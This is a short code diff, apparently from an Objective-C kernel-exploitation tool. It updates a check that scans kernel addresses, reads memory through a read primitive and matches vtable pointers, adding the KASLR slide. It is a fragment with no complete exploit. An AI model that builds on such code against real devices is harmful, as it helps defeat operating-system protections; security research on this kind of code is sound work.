@@ -1683,7 +1683,7 @@ static BOOL RouteBVtableHit(uint64_t storedVptr, uint64_t expectedLinkVA,
                 if (!RouteBIsKernelVA(cand)) continue;
                 uint64_t vptr = 0;
                 [self routeBReadQword:cand value:&vptr];
-                if (RouteBVtableHit(vptr, kRouteBVtableResource)) {
+                if (RouteBVtableHit(vptr, kRouteBVtableResource, self.slide)) {
                     resource = cand; resOff = resourceOffsets[i];
                     break;
                 }
